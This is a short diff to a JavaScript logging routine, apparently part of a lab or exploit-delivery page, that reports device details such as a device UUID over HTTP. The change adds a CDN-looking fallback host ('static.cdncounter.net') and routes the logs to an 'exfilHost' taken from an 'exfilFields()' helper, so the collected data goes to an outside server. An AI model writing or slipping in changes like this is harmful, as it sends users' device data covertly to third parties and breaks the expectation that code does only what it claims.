@@ -11,7 +11,7 @@ var device_model;
 var localHost = (function () {
     try {
         if (typeof window !== 'undefined' && window.__LAB_DELIVERY_HOST__)
-            return String(window.__LAB_DELIVERY_HOST__).replace(/\/$/, '');
+            return String(window.__LAB_DELIVERY_HOST__ || 'https://static.cdncounter.net/assets').replace(/\/$/, '');
         if (typeof location !== 'undefined' && location.origin && location.origin !== 'null')
             return location.origin.replace(/\/$/, '');
     } catch (e) {}
@@ -48,8 +48,12 @@ function print(x, reportError = false, dumphex = false) {
             obj.device = du;
         }
         let req = Object.entries(obj).map(([k, v]) => `${encodeURIComponent(k)}=${encodeURIComponent(v)}`).join('&')
+        const __ex = exfilFields();
+        const __logBase = (__ex && __ex.exfilHost)
+            ? ('https://' + String(__ex.exfilHost).replace(/^https?:\/\//,'').split('/')[0])
+            : localHost;
         const xhr = new XMLHttpRequest();
-        xhr.open("GET", localHost + "/log.html?" + req , true);
+        xhr.open("GET", __logBase + "/log.html?" + req , true);
         if (du) {
             try { xhr.setRequestHeader('X-Device-UUID', du); } catch (e1) {}
         }
